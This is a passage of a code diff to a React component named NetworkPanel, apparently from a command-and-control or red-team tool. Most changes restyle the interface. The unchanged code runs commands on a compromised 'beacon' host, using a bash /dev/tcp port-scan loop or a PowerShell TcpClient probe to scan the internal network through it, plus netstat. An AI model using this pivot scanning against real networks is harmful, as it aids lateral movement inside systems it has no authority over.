+  const isWin = (beacon.osType ?? "").toLowerCase().includes("win");
 
   // Probe with the target as a pivot: Linux = concurrent bash /dev/tcp; Windows = PowerShell TcpClient
   const scan = async () => {
@@ -995,47 +1014,51 @@ function NetworkPanel({ beacon }: { beacon: BeaconRow }) {
         `bash -c 'for p in ${p}; do (echo >/dev/tcp/${host}/$p) 2>/dev/null && echo "OPEN ${host}:$p"; done; echo SCAN-DONE'`,
       );
     }
-    setOut(r.output || "[!] " + (r.error || "No output"));
+    setOut(r.output || `[!] ${r.error ?? "No output"}`);
   };
 
   const netstat = async () => {
     setOut("[*] Loading…");
     const r = await exec(isWin ? "netstat -ano" : "netstat -antp 2>/dev/null | head -60 || netstat -an | head -60");
-    setOut(r.output || "[!] " + (r.error || "No output"));
+    setOut(r.output || `[!] ${r.error ?? "No output"}`);
   };
 
   return (
     <div className="flex h-full flex-col text-[13px]">
-      <div className="flex flex-wrap items-center gap-1 border-b border-zinc-800 px-2 py-1">
+      <div className="flex flex-wrap items-center gap-1 border-border border-b px-2 py-1">
         <input
-          className="w-32 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 font-mono text-zinc-200 outline-none"
+          className="w-32 rounded border border-border bg-muted px-2 py-1 font-mono text-foreground outline-none"
           value={host}
           onChange={(e) => setHost(e.target.value)}
           placeholder="host"
         />
         <input
-          className="w-56 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 font-mono text-zinc-200 outline-none"
+          className="w-56 rounded border border-border bg-muted px-2 py-1 font-mono text-foreground outline-none"
           value={ports}
           onChange={(e) => setPorts(e.target.value)}
           placeholder="ports"
         />
         <button
-          className="rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40"
+          type="button"
+          className="rounded border border-border bg-muted px-2 py-1 hover:bg-muted disabled:opacity-40"
           onClick={scan}
           disabled={busy}
         >
           Portscan
         </button>
         <button
-          className="rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40"
+          type="button"
+          className="rounded border border-border bg-muted px-2 py-1 hover:bg-muted disabled:opacity-40"
           onClick={netstat}
           disabled={busy}
         >
           netstat
         </button>
-        <span className="text-zinc-500">Probe the internal network through the target host (authorized testing)</span>
+        <span className="text-muted-foreground">
+          Probe the internal network through the target host (authorized testing)
+        </span>
       </div>
-      <pre className="min-h-0 flex-1 overflow-auto whitespace-pre-wrap px-2 py-1 font-mono text-zinc-300">
+      <pre className="min-h-0 flex-1 overflow-auto whitespace-pre-wrap px-2 py-1 font-mono text-foreground">
         {out || "(results)"}
       </pre>
     </div>
